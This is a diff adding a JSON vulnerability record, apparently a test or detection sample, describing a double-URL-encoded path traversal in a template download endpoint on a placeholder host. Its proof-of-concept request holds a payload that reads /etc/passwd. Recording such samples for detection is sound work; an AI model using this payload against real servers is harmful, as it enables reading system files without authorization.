@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0049",
+  "vuln_type": "path_traversal",
+  "cwe": "CWE-22",
+  "title": "模板下载接口双重编码路径穿越",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "files.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://files.example.com/template/download?file=%252e%252e%252fetc%252fpasswd",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://files.example.com/"
+    },
+    "query": {"file": "%252e%252e%252fetc/passwd"},
+    "client_ip": "198.51.100.193"
+  },
+  "description": "边界样本：双重 URL 编码穿越载荷（%252e 特征）"
+}
